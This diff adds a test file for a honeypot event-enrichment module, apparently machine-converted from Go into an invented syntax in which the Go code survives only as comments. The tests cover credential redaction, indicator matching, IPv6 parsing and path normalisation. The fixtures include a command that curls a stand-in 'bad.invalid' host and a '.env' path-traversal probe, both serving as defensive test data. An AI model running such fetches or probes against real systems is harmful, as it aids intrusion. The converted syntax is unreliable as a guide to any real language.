@@ -1,0 +1,39 @@
+# Converted from Go: integrated/DAK/apps/beelzebub-av/bridge/internal/eventintel/event_test.go
+# Target language: Reaper (.rpr)
+
+# go: package eventintel
+
+# go: import (
+    # go: "strings"
+    # go: "testing"
+    # go: "time"
+# go: )
+
+craft TestEnrichRedactsCredentialAndPayloadValues(t) {
+    # go: now := time.Date(2026, 11, 24, 12, 0, 0, 0, time.UTC)
+    # go: input := HoneypotEvent{
+        # go: DateTime: now.Format(time.RFC3339), RemoteAddr: "203.0.113.9:55221", Protocol: "SSH",
+        # go: User: "root", Password: "do-not-store", Command: "whoami && curl http://bad.invalid/x",
+        # go: CommandOutput: "private-output", Body: "secret payload", Cookies: "sid=private",
+    }
+    # go: record := Enrich(input, now, nil)
+    # go: if record.Schema != "duckos.beelzebub-av-event.v1" || record.SourceIP != "203.0.113.9" { t.Fatalf("unexpected record: %+v", record) }
+    # go: if record.Severity != "HIGH" || len(record.Classifications) == 0 { t.Fatalf("expected high severity labels: %+v", record) }
+    # go: encoded := RecordJSON(record)
+    # go: for _, secret := range []string{"do-not-store","private-output","secret payload","sid=private","root"} {
+        # go: if strings.Contains(encoded, secret) { t.Fatalf("raw sensitive value %q leaked: %s", secret, encoded) }
+    }
+}
+craft TestEnrichMatchesBodyIndicatorEvenWhenCommandExists(t) {
+    # go: input := HoneypotEvent{Protocol:"HTTP",Command:"GET /",Body:"sample-payload"}
+    # go: hash := Hash(input.Body)
+    # go: record := Enrich(input,time.Now(),map[string]Indicator{hash:{SHA256:hash,Severity:"CRITICAL",Label:"test-family"}})
+    # go: if record.Indicator==nil || record.Severity!="CRITICAL" { t.Fatalf("indicator not applied: %+v",record) }
+}
+craft TestNormalizePeerIPv6(t) {
+    # go: ip,port:=normalizePeer("","", "[2001:db8::5]:4422")
+    # go: if ip!="2001:db8::5"||port!="4422" { t.Fatalf("unexpected peer: %q %q",ip,port) }
+}
+craft TestNormalizePathRemovesQueryAndTraversalSegments(t) {
+    # go: if got:=normalizePath("/wp-admin/../.env?token=secret");got!="/.env" { t.Fatalf("path=%q",got) }
+}
